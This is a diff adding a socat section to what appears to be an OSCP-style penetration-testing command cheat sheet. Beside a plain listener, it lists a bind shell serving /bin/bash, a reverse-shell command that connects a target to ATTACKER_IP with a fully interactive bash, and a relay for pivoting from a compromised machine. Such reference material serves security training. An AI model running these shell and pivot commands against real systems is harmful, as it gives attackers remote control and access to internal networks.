@@ -1,0 +1,28 @@
+<section class="tool-section" id="socat" data-category="Misc">
+  <div class="section-header">
+    <div class="section-icon">🔗</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Misc</div>
+      <h1 class="section-title">Socat</h1>
+      <div class="section-desc">Advanced Netcat replacement supporting full duplex streams, SSL, SOCKS, and complex port forwarding.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span></div>
+    </div>
+  </div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="socat TCP-LISTEN:4444,reuseaddr,fork STDOUT" data-desc="Basic listener">
+      <div class="cmd-card-header"><span class="cmd-label">Listener</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'socat TCP-LISTEN:4444,reuseaddr,fork STDOUT')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">socat TCP-LISTEN:4444,reuseaddr,fork STDOUT</div><div class="cmd-desc">Listen on port 4444. <code>reuseaddr</code> allows reuse, <code>fork</code> handles multiple connections.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash,pty,stderr,setsid,sigint,sane" data-desc="Fully interactive TTY shell listener">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ Fully Interactive PTY Listener</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash,pty,stderr,setsid,sigint,sane')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code"># Attacker (listener):
+socat TCP-LISTEN:4444 FILE:`tty`,raw,echo=0
+# Target:
+socat TCP:ATTACKER_IP:4444 EXEC:/bin/bash,pty,stderr,setsid,sigint,sane</div><div class="cmd-desc">Fully interactive PTY shell — no need to upgrade! Tab completion, Ctrl+C, arrow keys all work. Best shell method when socat is available on target.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="socat TCP-LISTEN:8080,fork TCP:10.10.10.10:80" data-desc="Port forward via socat relay">
+      <div class="cmd-card-header"><span class="cmd-label">Port Forwarding Relay</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'socat TCP-LISTEN:8080,fork TCP:10.10.10.10:80')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">socat TCP-LISTEN:8080,fork TCP:10.10.10.10:80</div><div class="cmd-desc">Relay connections from local port 8080 to remote 10.10.10.10:80. Useful for pivoting — run on compromised machine to expose internal service.</div></div>
+    </div>
+  </div>
+</section>
